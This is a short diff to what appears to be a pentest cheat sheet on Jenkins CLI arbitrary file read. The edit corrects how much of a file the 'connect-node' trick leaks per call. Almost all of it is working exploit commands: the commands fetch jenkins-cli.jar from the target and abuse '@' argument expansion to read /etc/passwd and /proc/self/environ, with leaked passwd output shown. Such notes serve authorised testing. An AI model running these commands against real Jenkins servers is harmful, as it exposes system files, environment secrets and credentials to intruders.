@@ -316,9 +316,10 @@ curl -sLO http://target:8080/jnlpJars/jenkins-cli.jar
 java -jar jenkins-cli.jar -s http://target:8080/ -http help 1 @/etc/passwd
 # → ERROR: Too many arguments: root:x:0:0:root:/root:/bin/bash
 
-# Full file leaks via 'connect-node' (every line returned as a "no such agent" error)
+# connect-node echoes the first line inside a "no such agent" error. It is one line
+# per invocation; multi-arg commands (help, login) echo more, so repeat to walk the file.
 java -jar jenkins-cli.jar -s http://target:8080/ -http connect-node @/etc/passwd
-# → All passwd lines echoed back
+# -> first passwd line echoed back
 
 # Recon: env vars + JENKINS_HOME path
 java -jar jenkins-cli.jar -s http://target:8080/ -http help 1 @/proc/self/environ
